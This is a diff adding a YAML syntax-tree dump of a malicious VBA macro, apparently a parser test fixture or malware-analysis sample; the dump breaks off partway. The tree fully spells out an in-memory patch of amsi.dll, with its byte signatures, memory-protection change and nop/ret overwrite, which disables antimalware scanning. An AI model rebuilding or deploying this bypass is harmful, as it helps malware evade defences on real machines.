@@ -1,0 +1,5959 @@
+case: 9404cbeacd30e170fe03bfdeb54663cb1439ccf73309e172e11349aa64fdbd00
+modules:
+- path: scripts/9404cbeacd30e170fe03bfdeb54663cb1439ccf73309e172e11349aa64fdbd00/NewMacros.bas
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"NewMacros"'
+    - type: statement
+      line: 2
+      kind:
+        type: declare
+        visibility: private
+        ptr_safe: true
+        kind: function
+        name: GetProcAddress
+        lib: kernel32
+        alias: null
+        parameters:
+        - name: hModule
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: LongPtr
+          default: null
+        - name: lpProcName
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: String
+          default: null
+        return_type: LongPtr
+    - type: statement
+      line: 3
+      kind:
+        type: declare
+        visibility: private
+        ptr_safe: true
+        kind: function
+        name: LoadLibrary
+        lib: kernel32
+        alias: LoadLibraryA
+        parameters:
+        - name: lpLibFileName
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: String
+          default: null
+        return_type: LongPtr
+    - type: statement
+      line: 4
+      kind:
+        type: declare
+        visibility: private
+        ptr_safe: true
+        kind: function
+        name: VirtualProtect
+        lib: kernel32
+        alias: null
+        parameters:
+        - name: lpAddress
+          dimensions: null
+          mode: null
+          optional: false
+          param_array: false
+          typ: Any
+          default: null
+        - name: dwSize
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: LongPtr
+          default: null
+        - name: flNewProtect
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Long
+          default: null
+        - name: lpflOldProtect
+          dimensions: null
+          mode: null
+          optional: false
+          param_array: false
+          typ: Long
+          default: null
+        return_type: Long
+    - type: statement
+      line: 6
+      kind:
+        type: declare
+        visibility: private
+        ptr_safe: true
+        kind: sub
+        name: ByteSwapper
+        lib: kernel32.dll
+        alias: RtlFillMemory
+        parameters:
+        - name: Destination
+          dimensions: null
+          mode: null
+          optional: false
+          param_array: false
+          typ: Any
+          default: null
+        - name: Length
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Long
+          default: null
+        - name: Fill
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Byte
+          default: null
+        return_type: null
+    - type: statement
+      line: 8
+      kind:
+        type: declare
+        visibility: default
+        ptr_safe: true
+        kind: sub
+        name: Peek
+        lib: msvcrt
+        alias: memcpy
+        parameters:
+        - name: pDest
+          dimensions: null
+          mode: by_ref
+          optional: false
+          param_array: false
+          typ: Any
+          default: null
+        - name: pSource
+          dimensions: null
+          mode: by_ref
+          optional: false
+          param_array: false
+          typ: Any
+          default: null
+        - name: nBytes
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Long
+          default: null
+        return_type: null
+    - type: statement
+      line: 10
+      kind:
+        type: declare
+        visibility: private
+        ptr_safe: true
+        kind: function
+        name: CreateProcess
+        lib: kernel32
+        alias: CreateProcessA
+        parameters:
+        - name: lpApplicationName
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: String
+          default: null
+        - name: lpCommandLine
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: String
+          default: null
+        - name: lpProcessAttributes
+          dimensions: null
+          mode: null
+          optional: false
+          param_array: false
+          typ: Any
+          default: null
+        - name: lpThreadAttributes
+          dimensions: null
+          mode: null
+          optional: false
+          param_array: false
+          typ: Any
+          default: null
+        - name: bInheritHandles
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Long
+          default: null
+        - name: dwCreationFlags
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Long
+          default: null
+        - name: lpEnvironment
+          dimensions: null
+          mode: null
+          optional: false
+          param_array: false
+          typ: Any
+          default: null
+        - name: lpCurrentDriectory
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: String
+          default: null
+        - name: lpStartupInfo
+          dimensions: null
+          mode: null
+          optional: false
+          param_array: false
+          typ: STARTUPINFO
+          default: null
+        - name: lpProcessInformation
+          dimensions: null
+          mode: null
+          optional: false
+          param_array: false
+          typ: PROCESS_INFORMATION
+          default: null
+        return_type: Long
+    - type: statement
+      line: 11
+      kind:
+        type: declare
+        visibility: private
+        ptr_safe: true
+        kind: function
+        name: OpenProcess
+        lib: kernel32.dll
+        alias: null
+        parameters:
+        - name: dwAccess
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Long
+          default: null
+        - name: fInherit
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Integer
+          default: null
+        - name: hObject
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Long
+          default: null
+        return_type: Long
+    - type: statement
+      line: 12
+      kind:
+        type: declare
+        visibility: private
+        ptr_safe: true
+        kind: function
+        name: TerminateProcess
+        lib: kernel32
+        alias: null
+        parameters:
+        - name: hProcess
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Long
+          default: null
+        - name: uExitCode
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Long
+          default: null
+        return_type: Long
+    - type: statement
+      line: 13
+      kind:
+        type: declare
+        visibility: private
+        ptr_safe: true
+        kind: function
+        name: CloseHandle
+        lib: kernel32
+        alias: null
+        parameters:
+        - name: hObject
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Long
+          default: null
+        return_type: Long
+    - type: statement
+      line: 15
+      kind:
+        type: type_block
+        visibility: private
+        name: PROCESS_INFORMATION
+        fields:
+        - name: hProcess
+          dimensions: null
+          with_events: false
+          new: false
+          typ: Long
+          value: null
+        - name: hThread
+          dimensions: null
+          with_events: false
+          new: false
+          typ: Long
+          value: null
+        - name: dwProcessId
+          dimensions: null
+          with_events: false
+          new: false
+          typ: Long
+          value: null
+        - name: dwThreadId
+          dimensions: null
+          with_events: false
+          new: false
+          typ: Long
+          value: null
+    - type: statement
+      line: 22
+      kind:
+        type: type_block
+        visibility: private
+        name: STARTUPINFO
+        fields:
+        - name: cb
+          dimensions: null
+          with_events: false
+          new: false
+          typ: Long
+          value: null
+        - name: lpReserved
+          dimensions: null
+          with_events: false
+          new: false
+          typ: String
+          value: null
+        - name: lpDesktop
+          dimensions: null
+          with_events: false
+          new: false
+          typ: String
+          value: null
+        - name: lpTitle
+          dimensions: null
+          with_events: false
+          new: false
+          typ: String
+          value: null
+        - name: dwX
+          dimensions: null
+          with_events: false
+          new: false
+          typ: Long
+          value: null
+        - name: dwY
+          dimensions: null
+          with_events: false
+          new: false
+          typ: Long
+          value: null
+        - name: dwXSize
+          dimensions: null
+          with_events: false
+          new: false
+          typ: Long
+          value: null
+        - name: dwYSize
+          dimensions: null
+          with_events: false
+          new: false
+          typ: Long
+          value: null
+        - name: dwXCountChars
+          dimensions: null
+          with_events: false
+          new: false
+          typ: Long
+          value: null
+        - name: dwYCountChars
+          dimensions: null
+          with_events: false
+          new: false
+          typ: Long
+          value: null
+        - name: dwFillAttribute
+          dimensions: null
+          with_events: false
+          new: false
+          typ: Long
+          value: null
+        - name: dwFlags
+          dimensions: null
+          with_events: false
+          new: false
+          typ: Long
+          value: null
+        - name: wShowWindow
+          dimensions: null
+          with_events: false
+          new: false
+          typ: Integer
+          value: null
+        - name: cbReserved2
+          dimensions: null
+          with_events: false
+          new: false
+          typ: Integer
+          value: null
+        - name: lpReserved2
+          dimensions: null
+          with_events: false
+          new: false
+          typ: Long
+          value: null
+        - name: hStdInput
+          dimensions: null
+          with_events: false
+          new: false
+          typ: Long
+          value: null
+        - name: hStdOutput
+          dimensions: null
+          with_events: false
+          new: false
+          typ: Long
+          value: null
+        - name: hStdError
+          dimensions: null
+          with_events: false
+          new: false
+          typ: Long
+          value: null
+    - type: statement
+      line: 43
+      kind:
+        type: declaration
+        visibility: default
+        keyword: const
+        declarators:
+        - name: CREATE_NO_WINDOW
+          dimensions: null
+          with_events: false
+          new: false
+          typ: null
+          value:
+            source: '&H8000000'
+            kind:
+              type: literal
+              literal: number
+              value: '&H8000000'
+    - type: statement
+      line: 44
+      kind:
+        type: declaration
+        visibility: default
+        keyword: const
+        declarators:
+        - name: CREATE_NEW_CONSOLE
+          dimensions: null
+          with_events: false
+          new: false
+          typ: null
+          value:
+            source: '&H10'
+            kind:
+              type: literal
+              literal: number
+              value: '&H10'
+    - type: procedure
+      procedure:
+        line: 46
+        end_line: 53
+        name: LoadDll
+        kind: function
+        visibility: default
+        is_static: false
+        parameters:
+        - name: dll
+          dimensions: null
+          mode: null
+          optional: false
+          param_array: false
+          typ: String
+          default: null
+        - name: func
+          dimensions: null
+          mode: null
+          optional: false
+          param_array: false
+          typ: String
+          default: null
+        return_type: LongPtr
+        body:
+        - line: 48
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: AmsiDLL
+              dimensions: null
+              with_events: false
+              new: false
+              typ: LongPtr
+              value: null
+        - line: 50
+          kind:
+            type: assignment
+            target:
+              source: AmsiDLL
+              kind:
+                type: identifier
+                name: AmsiDLL
+            value:
+              source: LoadLibrary(dll)
+              kind:
+                type: call
+                callee:
+                  source: LoadLibrary
+                  kind:
+                    type: identifier
+                    name: LoadLibrary
+                args:
+                - name: null
+                  value:
+                    source: dll
+                    kind:
+                      type: identifier
+                      name: dll
+            set: false
+            explicit_let: false
+        - line: 51
+          kind:
+            type: assignment
+            target:
+              source: LoadDll
+              kind:
+                type: identifier
+                name: LoadDll
+            value:
+              source: GetProcAddress(AmsiDLL, func)
+              kind:
+                type: call
+                callee:
+                  source: GetProcAddress
+                  kind:
+                    type: identifier
+                    name: GetProcAddress
+                args:
+                - name: null
+                  value:
+                    source: AmsiDLL
+                    kind:
+                      type: identifier
+                      name: AmsiDLL
+                - name: null
+                  value:
+                    source: func
+                    kind:
+                      type: identifier
+                      name: func
+            set: false
+            explicit_let: false
+    - type: procedure
+      procedure:
+        line: 55
+        end_line: 79
+        name: GetTri
+        kind: function
+        visibility: default
+        is_static: false
+        parameters:
+        - name: LeakedBoltDll
+          dimensions: null
+          mode: null
+          optional: false
+          param_array: false
+          typ: LongPtr
+          default: null
+        - name: LeakedBoltTraverse
+          dimensions: null
+          mode: null
+          optional: false
+          param_array: false
+          typ: Integer
+          default: null
+        return_type: String
+        body:
+        - line: 57
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: LeakedPipe
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 58
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: LeakedBolt
+              dimensions: null
+              with_events: false
+              new: false
+              typ: LongPtr
+              value: null
+        - line: 59
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: LeakedBolt2
+              dimensions: null
+              with_events: false
+              new: false
+              typ: LongPtr
+              value: null
+        - line: 61
+          kind:
+            type: on_error
+            mode:
+              type: resume_next
+        - line: 63
+          kind:
+            type: assignment
+            target:
+              source: LeakedBolt2
+              kind:
+                type: identifier
+                name: LeakedBolt2
+            value:
+              source: LeakedBoltDll - LeakedBoltTraverse
+              kind:
+                type: binary
+                operator: '-'
+                left:
+                  source: LeakedBoltDll
+                  kind:
+                    type: identifier
+                    name: LeakedBoltDll
+                right:
+                  source: LeakedBoltTraverse
+                  kind:
+                    type: identifier
+                    name: LeakedBoltTraverse
+            set: false
+            explicit_let: false
+        - line: 65
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: i
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Integer
+              value: null
+        - line: 66
+          kind:
+            type: for_block
+            control:
+              type: counter
+              variable: i
+              start:
+                source: '0'
+                kind:
+                  type: literal
+                  literal: number
+                  value: '0'
+              end:
+                source: LeakedBoltTraverse
+                kind:
+                  type: identifier
+                  name: LeakedBoltTraverse
+              step: null
+            body:
+            - line: 67
+              kind:
+                type: call
+                callee:
+                  source: Peek
+                  kind:
+                    type: identifier
+                    name: Peek
+                args:
+                - source: LeakedBolt
+                  kind:
+                    type: identifier
+                    name: LeakedBolt
+                - source: ByVal (LeakedBolt2 + i)
+                  kind:
+                    type: by_val
+                    expression:
+                      source: (LeakedBolt2 + i)
+                      kind:
+                        type: parenthesized
+                        expression:
+                          source: LeakedBolt2 + i
+                          kind:
+                            type: binary
+                            operator: +
+                            left:
+                              source: LeakedBolt2
+                              kind:
+                                type: identifier
+                                name: LeakedBolt2
+                            right:
+                              source: i
+                              kind:
+                                type: identifier
+                                name: i
+                - source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                explicit_call: false
+            - line: 69
+              kind:
+                type: if_block
+                condition:
+                  source: LeakedBolt < 16
+                  kind:
+                    type: binary
+                    operator: <
+                    left:
+                      source: LeakedBolt
+                      kind:
+                        type: identifier
+                        name: LeakedBolt
+                    right:
+                      source: '16'
+                      kind:
+                        type: literal
+                        literal: number
+                        value: '16'
+                then_branch:
+                - line: 70
+                  kind:
+                    type: assignment
+                    target:
+                      source: FixedByteString
+                      kind:
+                        type: identifier
+                        name: FixedByteString
+                    value:
+                      source: '"0" & Hex(LeakedBolt)'
+                      kind:
+                        type: binary
+                        operator: '&'
+                        left:
+                          source: '"0"'
+                          kind:
+                            type: literal
+                            literal: string
+                            value: '0'
+                        right:
+                          source: Hex(LeakedBolt)
+                          kind:
+                            type: call
+                            callee:
+                              source: Hex
+                              kind:
+                                type: identifier
+                                name: Hex
+                            args:
+                            - name: null
+                              value:
+                                source: LeakedBolt
+                                kind:
+                                  type: identifier
+                                  name: LeakedBolt
+                    set: false
+                    explicit_let: false
+                - line: 71
+                  kind:
+                    type: assignment
+                    target:
+                      source: LeakedPipe
+                      kind:
+                        type: identifier
+                        name: LeakedPipe
+                    value:
+                      source: LeakedPipe & FixedByteString
+                      kind:
+                        type: binary
+                        operator: '&'
+                        left:
+                          source: LeakedPipe
+                          kind:
+                            type: identifier
+                            name: LeakedPipe
+                        right:
+                          source: FixedByteString
+                          kind:
+                            type: identifier
+                            name: FixedByteString
+                    set: false
+                    explicit_let: false
+                else_if_branches: []
+                else_branch:
+                - line: 73
+                  kind:
+                    type: assignment
+                    target:
+                      source: LeakedPipe
+                      kind:
+                        type: identifier
+                        name: LeakedPipe
+                    value:
+                      source: LeakedPipe & Hex(LeakedBolt)
+                      kind:
+                        type: binary
+                        operator: '&'
+                        left:
+                          source: LeakedPipe
+                          kind:
+                            type: identifier
+                            name: LeakedPipe
+                        right:
+                          source: Hex(LeakedBolt)
+                          kind:
+                            type: call
+                            callee:
+                              source: Hex
+                              kind:
+                                type: identifier
+                                name: Hex
+                            args:
+                            - name: null
+                              value:
+                                source: LeakedBolt
+                                kind:
+                                  type: identifier
+                                  name: LeakedBolt
+                    set: false
+                    explicit_let: false
+        - line: 77
+          kind:
+            type: assignment
+            target:
+              source: GetTri
+              kind:
+                type: identifier
+                name: GetTri
+            value:
+              source: LeakedPipe
+              kind:
+                type: identifier
+                name: LeakedPipe
+            set: false
+            explicit_let: false
+    - type: procedure
+      procedure:
+        line: 81
+        end_line: 88
+        name: gregs100
+        kind: function
+        visibility: default
+        is_static: false
+        parameters:
+        - name: LeakedBoltDll
+          dimensions: null
+          mode: null
+          optional: false
+          param_array: false
+          typ: LongPtr
+          default: null
+        - name: LeakedBoltTraverse
+          dimensions: null
+          mode: null
+          optional: false
+          param_array: false
+          typ: Integer
+          default: null
+        - name: InstructionInStringOffset
+          dimensions: null
+          mode: null
+          optional: false
+          param_array: false
+          typ: Integer
+          default: null
+        return_type: LongPtr
+        body:
+        - line: 83
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: memOffset
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Integer
+              value: null
+        - line: 85
+          kind:
+            type: assignment
+            target:
+              source: memOffset
+              kind:
+                type: identifier
+                name: memOffset
+            value:
+              source: (InstructionInStringOffset - 1) / 2
+              kind:
+                type: binary
+                operator: /
+                left:
+                  source: (InstructionInStringOffset - 1)
+                  kind:
+                    type: parenthesized
+                    expression:
+                      source: InstructionInStringOffset - 1
+                      kind:
+                        type: binary
+                        operator: '-'
+                        left:
+                          source: InstructionInStringOffset
+                          kind:
+                            type: identifier
+                            name: InstructionInStringOffset
+                        right:
+                          source: '1'
+                          kind:
+                            type: literal
+                            literal: number
+                            value: '1'
+                right:
+                  source: '2'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '2'
+            set: false
+            explicit_let: false
+        - line: 86
+          kind:
+            type: assignment
+            target:
+              source: gregs100
+              kind:
+                type: identifier
+                name: gregs100
+            value:
+              source: (LeakedBoltDll - LeakedBoltTraverse) + memOffset
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: (LeakedBoltDll - LeakedBoltTraverse)
+                  kind:
+                    type: parenthesized
+                    expression:
+                      source: LeakedBoltDll - LeakedBoltTraverse
+                      kind:
+                        type: binary
+                        operator: '-'
+                        left:
+                          source: LeakedBoltDll
+                          kind:
+                            type: identifier
+                            name: LeakedBoltDll
+                        right:
+                          source: LeakedBoltTraverse
+                          kind:
+                            type: identifier
+                            name: LeakedBoltTraverse
+                right:
+                  source: memOffset
+                  kind:
+                    type: identifier
+                    name: memOffset
+            set: false
+            explicit_let: false
+    - type: procedure
+      procedure:
+        line: 90
+        end_line: 142
+        name: x64_off
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 92
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: LeakedBoltDll
+              dimensions: null
+              with_events: false
+              new: false
+              typ: LongPtr
+              value: null
+        - line: 94
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: SBMB
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 95
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: SSMB
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 96
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: LeakedPipe
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 97
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: ASBPA
+              dimensions: null
+              with_events: false
+              new: false
+              typ: LongPtr
+              value: null
+        - line: 98
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: Gregs1
+              dimensions: null
+              with_events: false
+              new: false
+              typ: LongPtr
+              value: null
+        - line: 99
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: Gregs2
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Integer
+              value: null
+        - line: 101
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: InstructionInStringOffset
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Integer
+              value: null
+        - line: 102
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: Success
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Integer
+              value: null
+        - line: 104
+          kind:
+            type: assignment
+            target:
+              source: SBMB
+              kind:
+                type: identifier
+                name: SBMB
+            value:
+              source: '"4C8BDC49895B08"'
+              kind:
+                type: literal
+                literal: string
+                value: 4C8BDC49895B08
+            set: false
+            explicit_let: false
+        - line: 105
+          kind:
+            type: assignment
+            target:
+              source: SSMB
+              kind:
+                type: identifier
+                name: SSMB
+            value:
+              source: '"4883EC384533DB"'
+              kind:
+                type: literal
+                literal: string
+                value: 4883EC384533DB
+            set: false
+            explicit_let: false
+        - line: 106
+          kind:
+            type: assignment
+            target:
+              source: Gregs2
+              kind:
+                type: identifier
+                name: Gregs2
+            value:
+              source: '352'
+              kind:
+                type: literal
+                literal: number
+                value: '352'
+            set: false
+            explicit_let: false
+        - line: 107
+          kind:
+            type: assignment
+            target:
+              source: Success
+              kind:
+                type: identifier
+                name: Success
+            value:
+              source: '0'
+              kind:
+                type: literal
+                literal: number
+                value: '0'
+            set: false
+            explicit_let: false
+        - line: 109
+          kind:
+            type: assignment
+            target:
+              source: LeakedBoltDll
+              kind:
+                type: identifier
+                name: LeakedBoltDll
+            value:
+              source: LoadDll("amsi.dll", "AmsiUacInitialize")
+              kind:
+                type: call
+                callee:
+                  source: LoadDll
+                  kind:
+                    type: identifier
+                    name: LoadDll
+                args:
+                - name: null
+                  value:
+                    source: '"amsi.dll"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: amsi.dll
+                - name: null
+                  value:
+                    source: '"AmsiUacInitialize"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: AmsiUacInitialize
+            set: false
+            explicit_let: false
+        - line: 111
+          kind:
+            type: assignment
+            target:
+              source: LeakedPipe
+              kind:
+                type: identifier
+                name: LeakedPipe
+            value:
+              source: GetTri(LeakedBoltDll, Gregs2)
+              kind:
+                type: call
+                callee:
+                  source: GetTri
+                  kind:
+                    type: identifier
+                    name: GetTri
+                args:
+                - name: null
+                  value:
+                    source: LeakedBoltDll
+                    kind:
+                      type: identifier
+                      name: LeakedBoltDll
+                - name: null
+                  value:
+                    source: Gregs2
+                    kind:
+                      type: identifier
+                      name: Gregs2
+            set: false
+            explicit_let: false
+        - line: 113
+          kind:
+            type: assignment
+            target:
+              source: InstructionInStringOffset
+              kind:
+                type: identifier
+                name: InstructionInStringOffset
+            value:
+              source: InStr(LeakedPipe, SBMB)
+              kind:
+                type: call
+                callee:
+                  source: InStr
+                  kind:
+                    type: identifier
+                    name: InStr
+                args:
+                - name: null
+                  value:
+                    source: LeakedPipe
+                    kind:
+                      type: identifier
+                      name: LeakedPipe
+                - name: null
+                  value:
+                    source: SBMB
+                    kind:
+                      type: identifier
+                      name: SBMB
+            set: false
+            explicit_let: false
+        - line: 114
+          kind:
+            type: if_block
+            condition:
+              source: InstructionInStringOffset = 0
+              kind:
+                type: binary
+                operator: =
+                left:
+                  source: InstructionInStringOffset
+                  kind:
+                    type: identifier
+                    name: InstructionInStringOffset
+                right:
+                  source: '0'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '0'
+            then_branch: []
+            else_if_branches: []
+            else_branch:
+            - line: 117
+              kind:
+                type: assignment
+                target:
+                  source: ASBPA
+                  kind:
+                    type: identifier
+                    name: ASBPA
+                value:
+                  source: gregs100(LeakedBoltDll, Gregs2, InstructionInStringOffset)
+                  kind:
+                    type: call
+                    callee:
+                      source: gregs100
+                      kind:
+                        type: identifier
+                        name: gregs100
+                    args:
+                    - name: null
+                      value:
+                        source: LeakedBoltDll
+                        kind:
+                          type: identifier
+                          name: LeakedBoltDll
+                    - name: null
+                      value:
+                        source: Gregs2
+                        kind:
+                          type: identifier
+                          name: Gregs2
+                    - name: null
+                      value:
+                        source: InstructionInStringOffset
+                        kind:
+                          type: identifier
+                          name: InstructionInStringOffset
+                set: false
+                explicit_let: false
+            - line: 119
+              kind:
+                type: assignment
+                target:
+                  source: Result
+                  kind:
+                    type: identifier
+                    name: Result
+                value:
+                  source: VirtualProtect(ByVal ASBPA, 32, 64, 0)
+                  kind:
+                    type: call
+                    callee:
+                      source: VirtualProtect
+                      kind:
+                        type: identifier
+                        name: VirtualProtect
+                    args:
+                    - name: null
+                      value:
+                        source: ByVal ASBPA
+                        kind:
+                          type: by_val
+                          expression:
+                            source: ASBPA
+                            kind:
+                              type: identifier
+                              name: ASBPA
+                    - name: null
+                      value:
+                        source: '32'
+                        kind:
+                          type: literal
+                          literal: number
+                          value: '32'
+                    - name: null
+                      value:
+                        source: '64'
+                        kind:
+                          type: literal
+                          literal: number
+                          value: '64'
+                    - name: null
+                      value:
+                        source: '0'
+                        kind:
+                          type: literal
+                          literal: number
+                          value: '0'
+                set: false
+                explicit_let: false
+            - line: 120
+              kind:
+                type: call
+                callee:
+                  source: ByteSwapper
+                  kind:
+                    type: identifier
+                    name: ByteSwapper
+                args:
+                - source: ByVal (ASBPA + 0)
+                  kind:
+                    type: by_val
+                    expression:
+                      source: (ASBPA + 0)
+                      kind:
+                        type: parenthesized
+                        expression:
+                          source: ASBPA + 0
+                          kind:
+                            type: binary
+                            operator: +
+                            left:
+                              source: ASBPA
+                              kind:
+                                type: identifier
+                                name: ASBPA
+                            right:
+                              source: '0'
+                              kind:
+                                type: literal
+                                literal: number
+                                value: '0'
+                - source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                - source: Val("&H" & "90")
+                  kind:
+                    type: call
+                    callee:
+                      source: Val
+                      kind:
+                        type: identifier
+                        name: Val
+                    args:
+                    - name: null
+                      value:
+                        source: '"&H" & "90"'
+                        kind:
+                          type: binary
+                          operator: '&'
+                          left:
+                            source: '"&H"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: '&H'
+                          right:
+                            source: '"90"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: '90'
+                explicit_call: false
+            - line: 121
+              kind:
+                type: call
+                callee:
+                  source: ByteSwapper
+                  kind:
+                    type: identifier
+                    name: ByteSwapper
+                args:
+                - source: ByVal (ASBPA + 1)
+                  kind:
+                    type: by_val
+                    expression:
+                      source: (ASBPA + 1)
+                      kind:
+                        type: parenthesized
+                        expression:
+                          source: ASBPA + 1
+                          kind:
+                            type: binary
+                            operator: +
+                            left:
+                              source: ASBPA
+                              kind:
+                                type: identifier
+                                name: ASBPA
+                            right:
+                              source: '1'
+                              kind:
+                                type: literal
+                                literal: number
+                                value: '1'
+                - source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                - source: Val("&H" & "C3")
+                  kind:
+                    type: call
+                    callee:
+                      source: Val
+                      kind:
+                        type: identifier
+                        name: Val
+                    args:
+                    - name: null
+                      value:
+                        source: '"&H" & "C3"'
+                        kind:
+                          type: binary
+                          operator: '&'
+                          left:
+                            source: '"&H"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: '&H'
+                          right:
+                            source: '"C3"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: C3
+                explicit_call: false
+            - line: 122
+              kind:
+                type: assignment
+                target:
+                  source: Success
+                  kind:
+                    type: identifier
+                    name: Success
+                value:
+                  source: Success + 1
+                  kind:
+                    type: binary
+                    operator: +
+                    left:
+                      source: Success
+                      kind:
+                        type: identifier
+                        name: Success
+                    right:
+                      source: '1'
+                      kind:
+                        type: literal
+                        literal: number
+                        value: '1'
+                set: false
+                explicit_let: false
+        - line: 126
+          kind:
+            type: assignment
+            target:
+              source: InstructionInStringOffset
+              kind:
+                type: identifier
+                name: InstructionInStringOffset
+            value:
+              source: InStr(LeakedPipe, SSMB)
+              kind:
+                type: call
+                callee:
+                  source: InStr
+                  kind:
+                    type: identifier
+                    name: InStr
+                args:
+                - name: null
+                  value:
+                    source: LeakedPipe
+                    kind:
+                      type: identifier
+                      name: LeakedPipe
+                - name: null
+                  value:
+                    source: SSMB
+                    kind:
+                      type: identifier
+                      name: SSMB
+            set: false
+            explicit_let: false
+        - line: 127
+          kind:
+            type: if_block
+            condition:
+              source: InstructionInStringOffset = 0
+              kind:
+                type: binary
+                operator: =
+                left:
+                  source: InstructionInStringOffset
+                  kind:
+                    type: identifier
+                    name: InstructionInStringOffset
+                right:
+                  source: '0'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '0'
+            then_branch: []
+            else_if_branches: []
+            else_branch:
+            - line: 130
+              kind:
+                type: assignment
+                target:
+                  source: Gregs1
+                  kind:
+                    type: identifier
+                    name: Gregs1
+                value:
+                  source: gregs100(LeakedBoltDll, Gregs2, InstructionInStringOffset)
+                  kind:
+                    type: call
+                    callee:
+                      source: gregs100
+                      kind:
+                        type: identifier
+                        name: gregs100
+                    args:
+                    - name: null
+                      value:
+                        source: LeakedBoltDll
+                        kind:
+                          type: identifier
+                          name: LeakedBoltDll
+                    - name: null
+                      value:
+                        source: Gregs2
+                        kind:
+                          type: identifier
+                          name: Gregs2
+                    - name: null
+                      value:
+                        source: InstructionInStringOffset
+                        kind:
+                          type: identifier
+                          name: InstructionInStringOffset
+                set: false
+                explicit_let: false
+            - line: 132
+              kind:
+                type: assignment
+                target:
+                  source: Result
+                  kind:
+                    type: identifier
+                    name: Result
+                value:
+                  source: VirtualProtect(ByVal Gregs1, 32, 64, 0)
+                  kind:
+                    type: call
+                    callee:
+                      source: VirtualProtect
+                      kind:
+                        type: identifier
+                        name: VirtualProtect
+                    args:
+                    - name: null
+                      value:
+                        source: ByVal Gregs1
+                        kind:
+                          type: by_val
+                          expression:
+                            source: Gregs1
+                            kind:
+                              type: identifier
+                              name: Gregs1
+                    - name: null
+                      value:
+                        source: '32'
+                        kind:
+                          type: literal
+                          literal: number
+                          value: '32'
+                    - name: null
+                      value:
+                        source: '64'
+                        kind:
+                          type: literal
+                          literal: number
+                          value: '64'
+                    - name: null
+                      value:
+                        source: '0'
+                        kind:
+                          type: literal
+                          literal: number
+                          value: '0'
+                set: false
+                explicit_let: false
+            - line: 133
+              kind:
+                type: call
+                callee:
+                  source: ByteSwapper
+                  kind:
+                    type: identifier
+                    name: ByteSwapper
+                args:
+                - source: ByVal (Gregs1 + 0)
+                  kind:
+                    type: by_val
+                    expression:
+                      source: (Gregs1 + 0)
+                      kind:
+                        type: parenthesized
+                        expression:
+                          source: Gregs1 + 0
+                          kind:
+                            type: binary
+                            operator: +
+                            left:
+                              source: Gregs1
+                              kind:
+                                type: identifier
+                                name: Gregs1
+                            right:
+                              source: '0'
+                              kind:
+                                type: literal
+                                literal: number
+                                value: '0'
+                - source: '1'
+                  kind:
